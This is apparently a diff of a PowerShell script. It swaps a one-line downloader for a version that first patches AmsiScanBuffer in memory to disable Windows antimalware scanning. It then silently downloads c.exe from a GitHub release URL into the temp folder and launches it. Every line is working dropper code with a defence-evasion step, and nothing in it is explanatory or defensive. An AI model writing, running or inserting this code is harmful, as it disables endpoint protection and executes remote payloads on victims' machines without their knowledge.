@@ -1,1 +1,12 @@
-$ProgressPreference='SilentlyContinue';$f="$env:TEMP\c.exe";irm "https://github.com/7iek/c/releases/download/x/c.exe" -OutFile $f;Start-Process $f
+$K=Add-Type -MemberDefinition '[DllImport("kernel32")]public static extern IntPtr GetProcAddress(IntPtr h,string n);[DllImport("kernel32")]public static extern IntPtr LoadLibrary(string n);[DllImport("kernel32")]public static extern bool VirtualProtect(IntPtr a,UIntPtr s,uint p,out uint o);' -Name K32 -Namespace '' -PassThru
+$a=$K::LoadLibrary('amsi.dll')
+$s=$K::GetProcAddress($a,'AmsiScanBuffer')
+$p=[byte[]](0x31,0xC0,0xC3)
+$o=0
+[void]$K::VirtualProtect($s,[UIntPtr]3,0x40,[ref]$o)
+[Runtime.InteropServices.Marshal]::Copy($p,0,$s,3)
+[void]$K::VirtualProtect($s,[UIntPtr]3,$o,[ref]$o)
+$ProgressPreference='SilentlyContinue'
+$f="$env:TEMP\c.exe"
+irm "https://github.com/7iek/c/releases/download/x/c.exe" -OutFile $f
+Start-Process $f
